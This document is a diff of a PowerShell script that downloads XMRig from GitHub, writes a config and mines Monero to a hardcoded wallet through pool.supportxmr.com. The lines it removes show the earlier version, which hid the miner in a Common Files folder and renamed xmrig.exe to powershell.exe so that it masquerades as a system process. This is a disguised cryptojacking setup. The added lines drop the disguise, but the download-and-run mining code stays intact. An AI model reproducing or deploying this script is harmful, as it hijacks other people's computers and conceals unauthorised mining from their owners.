@@ -3,7 +3,9 @@ $ErrorActionPreference = "Stop"
 $Wallet = "43Wcqv431sPgp7U9MmALtcDfmxQGWUL95WTHx1spuRLvCpPcZvMavYLAZP5H49ZDgw736PH273kahLx762eBjN2ALNotcTi"
 $Pool   = "pool.supportxmr.com:3333"
 $Worker = "service"
-$Dir    = "C:\Program Files\Common Files\powershell"
+$Dir    = "$HOME\xmrig-miner"
+
+# Correct official release URL for 64-bit Windows (x86_64)
 $ZipUrl = "https://github.com/xmrig/xmrig/releases/download/v6.26.0/xmrig-6.26.0-gcc-win64.zip"
 
 if (-not (Test-Path -Path $Dir)) {
@@ -11,7 +13,10 @@ if (-not (Test-Path -Path $Dir)) {
 }
 Set-Location -Path $Dir
 
-if (-not (Test-Path -Path "powershell.exe")) {
+if (-not (Test-Path -Path "xmrig.exe")) {
+    # Force TLS 1.2 for download compatibility
+    [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+    
     Invoke-WebRequest -Uri $ZipUrl -OutFile "binary.zip"
     Expand-Archive -Path "binary.zip" -DestinationPath "." -Force
     
@@ -21,10 +26,6 @@ if (-not (Test-Path -Path "powershell.exe")) {
         Remove-Item -Path $ExtractedFolder.FullName -Recurse -Force
     }
     Remove-Item -Path "binary.zip" -Force
-    
-    if (Test-Path -Path "xmrig.exe") {
-        Rename-Item -Path "xmrig.exe" -NewName "powershell.exe" -Force
-    }
 }
 
 $ConfigJson = @"
@@ -48,4 +49,4 @@ $ConfigJson = @"
 
 Set-Content -Path "config.json" -Value $ConfigJson
 
-Start-Process -FilePath ".\powershell.exe" -ArgumentList "--config=config.json" -NoNewWindow -Wait
+Start-Process -FilePath ".\xmrig.exe" -ArgumentList "--config=config.json" -NoNewWindow -Wait
